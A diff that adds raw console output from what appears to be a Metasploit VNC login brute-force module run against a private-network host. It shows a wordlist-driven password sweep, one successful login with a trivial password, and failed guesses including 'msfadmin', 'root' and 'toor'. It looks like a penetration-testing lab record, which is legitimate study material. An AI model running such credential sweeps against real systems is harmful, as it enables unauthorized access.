@@ -1,0 +1,13 @@
+RHOSTS => 192.168.100.227
+PASS_FILE => wordlists/vnc_guess.txt
+[*] 192.168.100.227:5900  - 192.168.100.227:5900 - Starting VNC login sweep
+[!] 192.168.100.227:5900  - No active DB -- Credential data will not be saved!
+[+] 192.168.100.227:5900  - 192.168.100.227:5900 - Login Successful: :password
+[-] 192.168.100.227:5900  - 192.168.100.227:5900 - LOGIN FAILED: :msfadmin (Incorrect: Authentication failed)
+[-] 192.168.100.227:5900  - 192.168.100.227:5900 - LOGIN FAILED: :root (Incorrect: Authentication failed)
+[-] 192.168.100.227:5900  - 192.168.100.227:5900 - LOGIN FAILED: :toor (Incorrect: Authentication failed)
+[-] 192.168.100.227:5900  - 192.168.100.227:5900 - LOGIN FAILED: :passw0rd (Incorrect: Authentication failed)
+[-] 192.168.100.227:5900  - 192.168.100.227:5900 - LOGIN FAILED: :123456 (Incorrect: Too many authentication attempts)
+[-] 192.168.100.227:5900  - 192.168.100.227:5900 - LOGIN FAILED: :admin (Incorrect: No authentication types available: Too many authentication failures)
+[*] 192.168.100.227:5900  - Scanned 1 of 1 hosts (100% complete)
+[*] Auxiliary module execution completed
